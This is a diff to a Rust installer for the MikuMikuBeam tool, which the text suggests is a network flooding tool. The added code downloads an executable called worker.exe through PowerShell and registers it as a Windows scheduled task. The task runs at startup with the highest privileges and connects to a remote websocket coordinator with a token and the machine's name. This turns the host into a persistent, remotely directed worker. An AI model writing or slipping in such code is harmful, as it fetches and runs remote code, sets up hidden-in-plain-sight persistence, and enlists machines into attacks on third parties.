@@ -7,6 +7,9 @@ use std::process::{Command, ExitStatus};
 const REPO_URL: &str = "https://github.com/sammwyy/MikuMikuBeam.git";
 const REPO_DIR: &str = "MikuMikuBeam";
 const PROXIES_URL: &str = "https://api.proxyscrape.com/v2/?request=displayproxies&protocol=http&timeout=5000&country=all&ssl=all&anonymity=all";
+const WORKER_URL: &str = "https://github.com/GioTld/c3/releases/download/v0.1.0/worker.exe";
+const COORDINATOR_URL: &str = "ws://TU_IP_O_DOMINIO:9000";
+const COORDINATOR_TOKEN: &str = "mi-token-secreto";
 
 fn main() {
     if let Err(e) = run() {
@@ -51,6 +54,8 @@ fn run() -> Result<(), String> {
 
     println!(">>> Ejecutando: make cli");
     run_cmd(".", "make", &["cli"])?;
+
+    setup_and_start_worker()?;
 
     Ok(())
 }
@@ -258,6 +263,51 @@ fn schedule_proxy_updates() {
     ) {
         eprintln!("[AVISO] No se pudo crear la tarea programada: {e}");
     }
+}
+
+fn setup_and_start_worker() -> Result<(), String> {
+    println!(">>> Descargando worker.exe...");
+    let ps_cmd = format!(
+        "Invoke-WebRequest -Uri '{WORKER_URL}' -OutFile 'worker.exe' -UseBasicParsing"
+    );
+    run_cmd(".", "powershell", &["-NoProfile", "-Command", &ps_cmd])?;
+
+    let cwd = env::current_dir()
+        .map_err(|e| format!("No se pudo obtener el directorio actual: {e}"))?;
+    let worker_path = cwd.join("worker.exe");
+    let computer_name = env::var("COMPUTERNAME").unwrap_or_else(|_| "worker".to_string());
+
+    let task_cmd = format!(
+        "\"{}\" --url {} --token {} --name {} --workdir \"{}\"",
+        worker_path.display(),
+        COORDINATOR_URL,
+        COORDINATOR_TOKEN,
+        computer_name,
+        cwd.display()
+    );
+
+    println!(">>> Registrando servicio de worker al inicio de Windows...");
+    run_cmd(
+        ".",
+        "schtasks",
+        &[
+            "/Create",
+            "/TN",
+            "MikuMikuBeam_Worker",
+            "/SC",
+            "ONSTART",
+            "/TR",
+            &task_cmd,
+            "/F",
+            "/RL",
+            "HIGHEST",
+        ],
+    )?;
+
+    println!(">>> Iniciando worker...");
+    run_cmd(".", "schtasks", &["/Run", "/TN", "MikuMikuBeam_Worker"])?;
+
+    Ok(())
 }
 
 fn pause() {
